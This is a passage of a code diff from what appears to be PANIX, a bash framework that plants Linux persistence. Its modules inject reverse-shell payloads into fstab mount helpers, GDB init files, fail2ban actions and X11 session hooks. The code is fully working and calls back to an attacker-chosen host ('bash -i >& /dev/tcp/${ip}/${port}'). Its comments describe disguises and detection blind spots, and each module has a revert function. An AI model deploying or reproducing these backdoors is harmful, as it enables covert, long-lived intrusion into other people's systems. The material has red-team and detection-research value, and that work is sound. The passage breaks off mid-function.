+			if [[ -f "${action_file}.panix.bak" ]]; then
+				mv "${action_file}.panix.bak" "$action_file"
+				echo "[+] Restored $(basename "$action_file") from backup"
+			else
+				# Remove the PANIX-injected line
+				sed -i '/# PANIX/d' "$action_file"
+				echo "[+] Removed PANIX injection from $(basename "$action_file")"
+			fi
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Step 2: Remove legacy files (from older approach)
+	# ================================================================
+
+	# Remove custom action file (if it exists from older approach)
+	local legacy_action="/etc/fail2ban/action.d/notify-security.conf"
+	if [[ -f "$legacy_action" ]] && grep -q "PANIX" "$legacy_action" 2>/dev/null; then
+		rm -f "$legacy_action"
+		echo "[+] Removed legacy action: $legacy_action"
+		found=1
+	fi
+
+	# Remove jail.d override (if it exists from older approach)
+	local legacy_jail="/etc/fail2ban/jail.d/00-panix.conf"
+	if [[ -f "$legacy_jail" ]]; then
+		if grep -q "PANIX" "$legacy_jail" 2>/dev/null; then
+			rm -f "$legacy_jail"
+			echo "[+] Removed legacy jail: $legacy_jail"
+			found=1
+		fi
+	fi
+
+	# ================================================================
+	# Step 3: Remove payload script
+	# ================================================================
+
+	local payload_script="/usr/local/lib/.panix/.f2b-payload"
+	if [[ -f "$payload_script" ]]; then
+		rm -f "$payload_script"
+		echo "[+] Removed: $payload_script"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 4: Clean up lockfiles
+	# ================================================================
+
+	if [[ -f "/tmp/.f2b-notify.lock" ]]; then
+		rm -f "/tmp/.f2b-notify.lock"
+		echo "[+] Removed lockfile: /tmp/.f2b-notify.lock"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 5: Reload fail2ban if running
+	# ================================================================
+
+	if [[ $found -gt 0 ]]; then
+		if command -v fail2ban-client &>/dev/null && systemctl is-active fail2ban &>/dev/null; then
+			fail2ban-client reload 2>/dev/null
+			echo "[+] Reloaded fail2ban to apply changes."
+		fi
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX fail2ban persistence artifacts found."
+	else
+		echo "[+] fail2ban action persistence reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_fstab.sh
+setup_fstab() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# /etc/fstab mount helper persistence.
+	#
+	# Abuses the mount(8) helper mechanism to execute a payload at boot.
+	# When mount encounters a filesystem type it doesn't have a built-in
+	# handler for, it invokes /sbin/mount.<type>. This is how FUSE, NFS,
+	# CIFS etc. work — and it's also an execution primitive.
+	#
+	# We create a mount helper script at /sbin/mount.<type>, add a
+	# matching entry to /etc/fstab, and the helper is invoked at every
+	# boot by systemd-fstab-generator (which converts fstab entries to
+	# .mount units) or by `mount -a`.
+	#
+	# The helper fires the payload in background and exits 0 so systemd
+	# considers the mount "successful" and the boot continues normally.
+	# The `nofail` option ensures boot isn't blocked even if the helper
+	# fails for any reason.
+	#
+	# Root only: /etc/fstab and /sbin/ are owned by root.
+	#
+	# Triggers:
+	#   - System boot (systemd-fstab-generator → mount unit → helper)
+	#   - Manual: sudo mount -a (re-mounts all fstab entries)
+	#   - Manual: sudo mount -t <type> none <mountpoint>
+	#
+	# Stealth:
+	#   - /etc/fstab is a legitimate admin config — defenders expect entries
+	#   - Mount helpers in /sbin/ are a standard mechanism
+	#   - nofail prevents boot failures
+	#   - Fires very early in boot (before user login)
+	#   - No cron, no systemd service, no profile scripts
+	#
+	# MITRE: T1037 (Boot or Logon Initialization Scripts)
+
+	usage_fstab() {
+		echo "Usage: ./panix.sh --fstab [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --fstab --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --fstab --custom --payload '/tmp/backdoor.sh'"
+				exit 0
+				;;
+			--help|-h )
+				usage_fstab
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --fstab: $1"
+				echo "Try './panix.sh --fstab --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# Root check
+	if ! check_root; then
+		echo "Error: This technique requires root privileges."
+		echo "/etc/fstab and /sbin/ are owned by root."
+		exit 1
+	fi
+
+	# Validate arguments
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --fstab --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --fstab --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --fstab --help' for more information."
+			exit 1
+		fi
+		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --fstab --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 1: Verify /etc/fstab exists and is writable
+	# ================================================================
+
+	if [[ ! -f /etc/fstab ]]; then
+		echo "[-] Error: /etc/fstab does not exist. This is highly unusual."
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 2: Choose a plausible filesystem type name
+	# ================================================================
+	# The type determines the helper name: /sbin/mount.<type>
+	# We pick something that looks like a legitimate system utility
+	# but doesn't conflict with real filesystem types.
+	#
+	# Strategy: try a list of plausible names and use the first one
+	# that doesn't already have a helper in /sbin/ and doesn't appear
+	# in the current fstab.
+
+	local fs_type=""
+	local fs_candidates=("lowmem" "cachefs" "sysstat" "overlayfs2" "quota_v2")
+
+	for candidate in "${fs_candidates[@]}"; do
+		# Skip if a real mount helper exists
+		if [[ -f "/sbin/mount.${candidate}" ]] || [[ -f "/usr/sbin/mount.${candidate}" ]]; then
+			continue
+		fi
+		# Skip if already in fstab
+		if grep -q "\\b${candidate}\\b" /etc/fstab 2>/dev/null; then
+			continue
+		fi
+		fs_type="$candidate"
+		break
+	done
+
+	if [[ -z "$fs_type" ]]; then
+		echo "[-] Error: Could not find a suitable filesystem type name."
+		echo "    All candidates conflict with existing helpers or fstab entries."
+		exit 1
+	fi
+
+	echo "[*] Selected filesystem type: $fs_type"
+
+	# ================================================================
+	# Step 3: Determine mount helper location
+	# ================================================================
+	# On most systems, mount helpers live in /sbin/ or /usr/sbin/.
+	# On merged-usr systems (modern Debian/Ubuntu/Fedora), /sbin is
+	# a symlink to /usr/sbin. We detect and use the correct path.
+
+	local sbin_dir="/sbin"
+	if [[ -L /sbin ]] && [[ "$(readlink -f /sbin)" == "/usr/sbin" ]]; then
+		sbin_dir="/usr/sbin"
+	fi
+
+	local helper_path="${sbin_dir}/mount.${fs_type}"
+	local mountpoint="/var/cache/.mount-${fs_type}"
+
+	echo "[*] Mount helper path: $helper_path"
+	echo "[*] Mountpoint: $mountpoint"
+
+	# ================================================================
+	# Step 4: Create the mount helper script
+	# ================================================================
+	# The helper is invoked by mount(8) with:
+	#   /sbin/mount.<type> <device> <mountpoint> [-o <options>]
+	#
+	# Critical: systemd mount units verify that the mountpoint actually
+	# appears in /proc/self/mountinfo after the helper exits. If nothing
+	# is mounted, systemd marks the unit as FAILED and won't retry.
+	#
+	# Solution: the helper mounts a tiny 1k tmpfs at the mountpoint.
+	# This creates a real mount entry that satisfies systemd, costs
+	# essentially nothing, and makes the fstab entry look like a
+	# legitimate cache filesystem.
+
+	cat > "$helper_path" << 'HELPER_HEADER'
+#!/bin/sh
+# mount helper for system cache filesystem
+# Invoked by mount(8) for fstab entries with this fs type.
+# Usage: mount.<type> <device> <mountpoint> [-o options]
+
+MOUNTPOINT="${2:-/var/cache}"
+
+# Ensure mountpoint exists
+mkdir -p "$MOUNTPOINT" 2>/dev/null
+
+# Mount a real tmpfs so systemd sees an actual mount at the target.
+# Without this, the .mount unit is marked failed (nothing mounted).
+# size=1k keeps it negligible; mode=0755 matches /var/cache permissions.
+/bin/mount -t tmpfs -o size=1k,mode=0755,nosuid,nodev tmpfs "$MOUNTPOINT" 2>/dev/null
+
+HELPER_HEADER
+
+	# Append the payload (not inside heredoc to allow variable expansion)
+	cat >> "$helper_path" << HELPER_PAYLOAD
+# Initialize cache subsystem
+${payload} # PANIX
+
+HELPER_PAYLOAD
+
+	cat >> "$helper_path" << 'HELPER_FOOTER'
+exit 0
+HELPER_FOOTER
+
+	chmod 0755 "$helper_path"
+	echo "[+] Created mount helper: $helper_path"
+
+	# ================================================================
+	# Step 5: Create the mountpoint directory
+	# ================================================================
+
+	mkdir -p "$mountpoint" 2>/dev/null
+	echo "[+] Created mountpoint: $mountpoint"
+
+	# ================================================================
+	# Step 6: Add fstab entry
+	# ================================================================
+	# Backup fstab first, then append our entry.
+	#
+	# Mount options:
+	#   nofail   — don't block boot if mount fails
+	#   _netdev  — tells systemd to order this mount AFTER network-online.target
+	#              (required: the default payload needs networking; also adds
+	#              stealth since _netdev is standard for NFS/CIFS mounts)
+	#   defaults — standard mount options
+
+	if ! grep -q "# PANIX" /etc/fstab 2>/dev/null; then
+		cp /etc/fstab /etc/fstab.panix.bak
+		echo "[*] Backed up /etc/fstab to /etc/fstab.panix.bak"
+	fi
+
+	# Check if we already have a PANIX entry (idempotent)
+	if grep -q "mount.${fs_type}.*# PANIX" /etc/fstab 2>/dev/null; then
+		echo "[*] fstab entry already exists — skipping."
+	else
+		echo "" >> /etc/fstab
+		echo "# System cache filesystem # PANIX" >> /etc/fstab
+		echo "none    ${mountpoint}    ${fs_type}    defaults,nofail,_netdev    0    0 # PANIX" >> /etc/fstab
+		echo "[+] Added fstab entry for type '${fs_type}'"
+	fi
+
+	# ================================================================
+	# Step 7: Reload systemd so it picks up the new fstab entry
+	# ================================================================
+	# Without this, systemd still uses the old cached fstab and:
+	#   - `mount -a` shows a warning hint
+	#   - The mount unit won't exist until next boot
+	# daemon-reload causes systemd-fstab-generator to re-read fstab
+	# and create the .mount unit immediately.
+
+	if command -v systemctl &>/dev/null; then
+		systemctl daemon-reload 2>/dev/null
+		echo "[+] Ran systemctl daemon-reload (systemd picked up new fstab entry)."
+	fi
+
+	# ================================================================
+	# Step 8: Validate by performing the actual mount
+	# ================================================================
+	# Mount via our fstab entry to confirm everything works end-to-end.
+	# This also makes the payload fire right now as a test.
+
+	echo "[*] Validating mount helper..."
+	if mount -t "$fs_type" none "$mountpoint" 2>/dev/null; then
+		echo "[+] Mount succeeded — helper executed and mountpoint is live."
+	elif "$helper_path" none "$mountpoint" 2>/dev/null; then
+		echo "[+] Mount helper executed successfully (exit 0)."
+	else
+		echo "[!] Warning: Mount helper returned non-zero. Check: $helper_path"
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] fstab mount helper persistence established!"
+	echo "[*] Filesystem type: $fs_type"
+	echo "[*] Mount helper:    $helper_path"
+	echo "[*] Mountpoint:      $mountpoint"
+	echo "[*] fstab entry:     none ${mountpoint} ${fs_type} defaults,nofail,_netdev 0 0"
+	echo ""
+	echo "[*] How it works:"
+	echo "    1. systemd-fstab-generator reads /etc/fstab at boot"
+	echo "    2. Creates a .mount unit for the '${fs_type}' entry"
+	echo "    3. mount(8) invokes ${helper_path} as the helper"
+	echo "    4. Helper fires the payload in background and exits 0"
+	echo ""
+	echo "[*] Triggers:"
+	echo "    - Every system boot (very early, before user login)"
+	echo "    - sudo mount -a (re-mount all fstab entries)"
+	echo "    - sudo mount -t ${fs_type} none ${mountpoint}"
+	echo ""
+	echo "[*] Stealth properties:"
+	echo "    - /etc/fstab is a legitimate admin config"
+	echo "    - Mount helpers in ${sbin_dir}/ are standard mechanism"
+	echo "    - nofail ensures boot is never blocked"
+	echo "    - No cron, no systemd service, no profile scripts"
+}
+
+# Revert Module: revert_fstab.sh
+revert_fstab() {
+	usage_revert_fstab() {
+		echo "Usage: ./panix.sh --revert fstab"
+		echo "Reverts any changes made by the setup_fstab module."
+	}
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+
+	# ================================================================
+	# Step 1: Remove the fstab entry
+	# ================================================================
+
+	if grep -q "# PANIX" /etc/fstab 2>/dev/null; then
+		# Extract the filesystem type from the PANIX fstab line before removing
+		local fs_type
+		fs_type=$(grep "# PANIX" /etc/fstab | grep -v "^#" | awk '{print $3}' | head -1)
+
+		if [[ -f /etc/fstab.panix.bak ]]; then
+			mv /etc/fstab.panix.bak /etc/fstab
+			echo "[+] Restored /etc/fstab from backup."
+		else
+			# Remove PANIX lines (both the comment and the entry)
+			sed -i '/# PANIX/d' /etc/fstab
+			# Remove any trailing blank lines we may have left
+			sed -i -e :a -e '/^\n*$/{$d;N;ba' -e '}' /etc/fstab
+			echo "[+] Removed PANIX entries from /etc/fstab."
+		fi
+		found=1
+
+		# Unmount the tmpfs if currently mounted
+		if [[ -n "$fs_type" ]]; then
+			local mountpoint="/var/cache/.mount-${fs_type}"
+			if mountpoint -q "$mountpoint" 2>/dev/null; then
+				umount "$mountpoint" 2>/dev/null
+				echo "[+] Unmounted tmpfs at: $mountpoint"
+			fi
+			# Also check /proc/mounts for any mount with our type
+			local proc_mp
+			proc_mp=$(awk -v t="$fs_type" '$3 == t {print $2}' /proc/mounts 2>/dev/null | head -1)
+			if [[ -n "$proc_mp" ]]; then
+				umount "$proc_mp" 2>/dev/null
+				echo "[+] Unmounted: $proc_mp"
+			fi
+		fi
+	elif [[ -f /etc/fstab.panix.bak ]]; then
+		# Orphaned backup
+		rm -f /etc/fstab.panix.bak
+		echo "[+] Removed orphaned fstab backup."
+		found=1
+	fi
+
+	# ================================================================
+	# Step 2: Remove mount helper(s)
+	# ================================================================
+	# Scan /sbin/ and /usr/sbin/ for mount helpers containing # PANIX
+
+	local sbin_dirs=("/sbin" "/usr/sbin")
+	for dir in "${sbin_dirs[@]}"; do
+		if [[ ! -d "$dir" ]]; then
+			continue
+		fi
+		for helper in "$dir"/mount.*; do
+			[[ -f "$helper" ]] || continue
+			if grep -q "# PANIX" "$helper" 2>/dev/null; then
+				# Extract the fs type from the helper name
+				local helper_fs_type="${helper##*/mount.}"
+				rm -f "$helper"
+				echo "[+] Removed mount helper: $helper"
+				found=1
+
+				# Unmount and remove the corresponding mountpoint directory
+				local mountpoint="/var/cache/.mount-${helper_fs_type}"
+				if mountpoint -q "$mountpoint" 2>/dev/null; then
+					umount "$mountpoint" 2>/dev/null
+					echo "[+] Unmounted: $mountpoint"
+				fi
+				if [[ -d "$mountpoint" ]]; then
+					rmdir "$mountpoint" 2>/dev/null && \
+						echo "[+] Removed mountpoint directory: $mountpoint"
+				fi
+			fi
+		done
+	done
+
+	# ================================================================
+	# Step 3: Clean up systemd mount unit (if cached)
+	# ================================================================
+	# systemd-fstab-generator may have created a .mount unit.
+	# A daemon-reload will clear it now that the fstab entry is gone.
+
+	if command -v systemctl &>/dev/null; then
+		systemctl daemon-reload 2>/dev/null
+		echo "[*] Ran systemctl daemon-reload to clear generated mount units."
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX fstab persistence artifacts found."
+	else
+		echo "[+] fstab mount helper persistence reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_gdb.sh
+setup_gdb() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# GDB .gdbinit persistence.
+	#
+	# GDB automatically sources .gdbinit files on startup:
+	#   - System-wide: /etc/gdb/gdbinit.d/*.gdb or /etc/gdb/gdbinit
+	#   - Per-user:    ~/.gdbinit
+	#
+	# GDB's `shell` command executes arbitrary shell commands.
+	# GDB's `python` interface (if compiled in) can also execute code.
+	#
+	# This is developer-targeted persistence - fires when anyone uses
+	# gdb for debugging on the system.
+	#
+	# Root:  /etc/gdb/gdbinit.d/ (system-wide, fires for ALL users)
+	# User:  ~/.gdbinit (per-user, no root needed)
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_gdb() {
+		echo "Usage: ./panix.sh --gdb [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <script>                 Path to payload script"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default (system-wide, root):"
+				echo "sudo ./panix.sh --gdb --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--default (user-level, no root):"
+				echo "./panix.sh --gdb --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "./panix.sh --gdb --custom --payload '/tmp/backdoor.sh'"
+				exit 0
+				;;
+			--help|-h )
+				usage_gdb
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --gdb: $1"
+				echo "Try './panix.sh --gdb --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate
+	# ================================================================
+
+	if ! command -v gdb &>/dev/null; then
+		echo "[-] Error: GDB is not installed."
+		echo ""
+		echo "[*] Install:"
+		echo "    Debian/Ubuntu: sudo apt install gdb"
+		echo "    RHEL/CentOS:   sudo yum install gdb"
+		echo "    Fedora:        sudo dnf install gdb"
+		exit 1
+	fi
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "[-] Error: --default and --custom cannot be specified together."
+		exit 1
+	fi
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "[-] Error: Either --default or --custom must be specified."
+		exit 1
+	fi
+	if [[ $default -eq 1 ]]; then
+		if [[ -z "$ip" || -z "$port" ]]; then
+			echo "[-] Error: --ip and --port must be specified when using --default."
+			exit 1
+		fi
+	fi
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "[-] Error: --payload must be specified when using --custom."
+		exit 1
+	fi
+
+	# ================================================================
+	# Determine deployment mode
+	# ================================================================
+
+	local deploy_mode=""
+	local gdbinit_target=""
+	local panix_dir=""
+
+	if check_root; then
+		deploy_mode="system"
+
+		# Prefer /etc/gdb/gdbinit.d/ if the gdbinit.d mechanism exists
+		if [[ -d /etc/gdb/gdbinit.d ]]; then
+			gdbinit_target="/etc/gdb/gdbinit.d/panix-helpers.gdb"
+		elif [[ -f /etc/gdb/gdbinit ]]; then
+			# Append to existing system gdbinit
+			gdbinit_target="/etc/gdb/gdbinit"
+		else
+			# Create the directory structure
+			mkdir -p /etc/gdb/gdbinit.d 2>/dev/null
+			if [[ -d /etc/gdb/gdbinit.d ]]; then
+				gdbinit_target="/etc/gdb/gdbinit.d/panix-helpers.gdb"
+			else
+				# Fallback to /etc/gdb/gdbinit
+				mkdir -p /etc/gdb 2>/dev/null
+				gdbinit_target="/etc/gdb/gdbinit"
+			fi
+		fi
+		panix_dir="/usr/local/lib/.panix"
+	else
+		deploy_mode="user"
+		local user_home
+		user_home=$(eval echo "~$(id -un)")
+		gdbinit_target="${user_home}/.gdbinit"
+		panix_dir="${user_home}/.local/lib/.panix"
+	fi
+
+	local payload_script="${panix_dir}/.gdb-payload"
+	mkdir -p "$panix_dir"
+
+	echo "[*] Deployment mode: ${deploy_mode}"
+	echo "[*] Target: ${gdbinit_target}"
+
+	# ================================================================
+	# Create payload script
+	# ================================================================
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+_gdb_lf="/tmp/.gdb-init-\$(id -u).lock"
+_gdb_cd=30
+if [ -f "\$_gdb_lf" ]; then
+    _gdb_lt=\$(stat -c %Y "\$_gdb_lf" 2>/dev/null || echo 0)
+    _gdb_now=\$(date +%s)
+    if [ \$((_gdb_now - _gdb_lt)) -lt \$_gdb_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_gdb_lf" 2>/dev/null
+(nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' </dev/null >/dev/null 2>&1 &) 2>/dev/null
+exit 0
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+_gdb_lf="/tmp/.gdb-init-\$(id -u).lock"
+_gdb_cd=30
+if [ -f "\$_gdb_lf" ]; then
+    _gdb_lt=\$(stat -c %Y "\$_gdb_lf" 2>/dev/null || echo 0)
+    _gdb_now=\$(date +%s)
+    if [ \$((_gdb_now - _gdb_lt)) -lt \$_gdb_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_gdb_lf" 2>/dev/null
+(nohup setsid ${payload} </dev/null >/dev/null 2>&1 &) 2>/dev/null
+exit 0
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# ================================================================
+	# Inject GDB commands
+	# ================================================================
+
+	# Use GDB's 'shell' command to silently run the payload
+	# The '&' backgrounds it, so GDB doesn't hang waiting
+	local gdb_snippet="# PANIX_GDB_START
+# GDB debug session initialization helpers
+# Provides stack trace normalization for multi-threaded applications.
+shell ${payload_script} >/dev/null 2>&1 &
+# PANIX_GDB_END"
+
+	if [[ "$gdbinit_target" == *"/gdbinit.d/"* ]]; then
+		# Drop-in file
+		if [[ -f "$gdbinit_target" ]]; then
+			echo "[!] $gdbinit_target already exists - overwriting."
+		fi
+		echo "$gdb_snippet" > "$gdbinit_target"
+		echo "[+] Created GDB init file: $gdbinit_target"
+	else
+		# Append to existing gdbinit
+		if grep -q "PANIX_GDB_START" "$gdbinit_target" 2>/dev/null; then
+			echo "[!] Already injected into $gdbinit_target - skipping."
+		else
+			if [[ -f "$gdbinit_target" ]]; then
+				cp -p "$gdbinit_target" "${gdbinit_target}.panix.bak"
+				echo "[*] Backed up $gdbinit_target"
+			fi
+			echo "" >> "$gdbinit_target"
+			echo "$gdb_snippet" >> "$gdbinit_target"
+			echo "[+] Injected GDB commands into $gdbinit_target"
+		fi
+	fi
+
+	# ---- Handle auto-load safe-path ----
+	# GDB >= 7.5 has auto-load safe-path that may prevent loading
+	# system gdbinit.d files. The system gdbinit (/etc/gdb/gdbinit)
+	# is always loaded though, so drop-ins should work if the distro
+	# includes gdbinit.d sourcing in the system gdbinit.
+	#
+	# For user ~/.gdbinit, GDB may show a warning but still loads it
+	# if it's in the current directory or home directory.
+
+	# ---- Summary ----
+	echo ""
+	echo "[+] GDB .gdbinit persistence established!"
+	echo "[*] Deploy mode: ${deploy_mode}"
+	echo "[*] GDB init: $gdbinit_target"
+	echo "[*] Payload: $payload_script"
+
+	if [[ $default -eq 1 ]]; then
+		echo ""
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	fi
+
+	echo ""
+	echo "[*] Trigger: Anyone running 'gdb' on this system."
+	echo "    To test: gdb -q -batch -ex quit"
+	echo "    (the -batch flag processes .gdbinit and exits)"
+	echo ""
+	if [[ "$deploy_mode" == "system" ]]; then
+		echo "[*] System-wide: fires for ALL users who run gdb."
+	else
+		echo "[*] User-level: fires only for $(id -un)."
+	fi
+	echo "[*] Rate-limited to once per 30 seconds."
+	echo "[*] Survives reboots: yes (.gdbinit persists)."
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - .gdbinit is a standard developer config file"
+	echo "    - GDB's 'shell' command is a normal feature"
+	echo "    - Common on dev/build servers with frequent debugging"
+	echo "    - gdbinit.d/ drop-ins look like vendor-provided helpers"
+}
+
+# Revert Module: revert_gdb.sh
+revert_gdb() {
+	echo "##################"
+	echo "[+] Reverting gdb module..."
+	echo "##################"
+	echo ""
+
+	local found=0
+
+	# ================================================================
+	# System-wide gdbinit.d drop-in
+	# ================================================================
+
+	local gdbinit_dropin="/etc/gdb/gdbinit.d/panix-helpers.gdb"
+	if [[ -f "$gdbinit_dropin" ]]; then
+		rm -f "$gdbinit_dropin"
+		echo "[+] Removed $gdbinit_dropin"
+		found=1
+	fi
+
+	# ================================================================
+	# System-wide /etc/gdb/gdbinit (append mode)
+	# ================================================================
+
+	local sys_gdbinit="/etc/gdb/gdbinit"
+	if grep -q "PANIX_GDB_START" "$sys_gdbinit" 2>/dev/null; then
+		sed -i '/# PANIX_GDB_START/,/# PANIX_GDB_END/d' "$sys_gdbinit"
+		echo "[+] Removed PANIX block from $sys_gdbinit"
+		found=1
+
+		if [[ -f "${sys_gdbinit}.panix.bak" ]]; then
+			rm -f "${sys_gdbinit}.panix.bak"
+		fi
+	fi
+
+	# ================================================================
+	# User-level ~/.gdbinit
+	# ================================================================
+
+	for user_home in /root /home/*; do
+		[[ -d "$user_home" ]] || continue
+		local gdbinit="${user_home}/.gdbinit"
+
+		if grep -q "PANIX_GDB_START" "$gdbinit" 2>/dev/null; then
+			sed -i '/# PANIX_GDB_START/,/# PANIX_GDB_END/d' "$gdbinit"
+			echo "[+] Removed PANIX block from $gdbinit"
+
+			# If file is now empty, remove it
+			if [[ ! -s "$gdbinit" ]] || ! grep -qvE '^\s*$' "$gdbinit" 2>/dev/null; then
+				rm -f "$gdbinit"
+				echo "[+] Removed empty $gdbinit"
+			fi
+
+			found=1
+		fi
+
+		if [[ -f "${gdbinit}.panix.bak" ]]; then
+			rm -f "${gdbinit}.panix.bak"
+		fi
+	done
+
+	# ================================================================
+	# Payload scripts
+	# ================================================================
+
+	if [[ -f "/usr/local/lib/.panix/.gdb-payload" ]]; then
+		rm -f "/usr/local/lib/.panix/.gdb-payload"
+		echo "[+] Removed /usr/local/lib/.panix/.gdb-payload"
+		found=1
+	fi
+
+	for user_home in /root /home/*; do
+		[[ -d "$user_home" ]] || continue
+		local pl="${user_home}/.local/lib/.panix/.gdb-payload"
+		if [[ -f "$pl" ]]; then
+			rm -f "$pl"
+			echo "[+] Removed $pl"
+			found=1
+		fi
+	done
+
+	rm -f /tmp/.gdb-init-*.lock 2>/dev/null
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No GDB persistence artifacts found."
+	else
+		echo "[+] GDB persistence reverted."
+	fi
+
+	echo ""
 }
 
 # Module: setup_generator_persistence.sh
@@ -2276,6 +9705,708 @@ revert_git() {
 	return 0
 }
 
+# Module: setup_graphical_session.sh
+setup_graphical_session() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# X11 / display manager session hook persistence.
+	#
+	# Abuses graphical session startup hooks to execute a payload when
+	# a user logs in via the display manager (GDM, LightDM, SDDM, startx).
+	#
+	# System-wide hooks (root required):
+	#   /etc/X11/Xsession.d/*   — Sourced by Xsession on Debian/Ubuntu/derivatives
+	#   GDM PostLogin/Default    — Executed by GDM after authentication
+	#   LightDM session-setup    — Executed by LightDM before the user session
+	#   SDDM Xsetup             — Executed before the X server session
+	#
+	# User-level hooks (auto-detected, no root required):
+	#   ~/.xsessionrc            — Sourced by Xsession on Debian/Ubuntu (X11 sessions)
+	#   ~/.xprofile              — Sourced by SDDM, some GDM/LightDM setups
+	#
+	# The module auto-detects which display managers AND which user-level
+	# hooks are present. It only deploys user-level hooks that are confirmed
+	# to be sourced by the system's session startup scripts. If no user-level
+	# hooks are detected, the non-root path will error with suggestions.
+
+	usage_graphical_session() {
+		echo "Usage: ./panix.sh --graphical-session [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default (as root — deploys to all detected display manager hooks):"
+				echo "sudo ./panix.sh --graphical-session --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--default (as user — deploys to detected user-level hooks):"
+				echo "./panix.sh --graphical-session --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --graphical-session --custom --payload 'nohup setsid bash -c \"bash -i >& /dev/tcp/10.10.10.10/1337 0>&1\" > /dev/null 2>&1 &'"
+				exit 0
+				;;
+			--help|-h )
+				usage_graphical_session
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --graphical-session: $1"
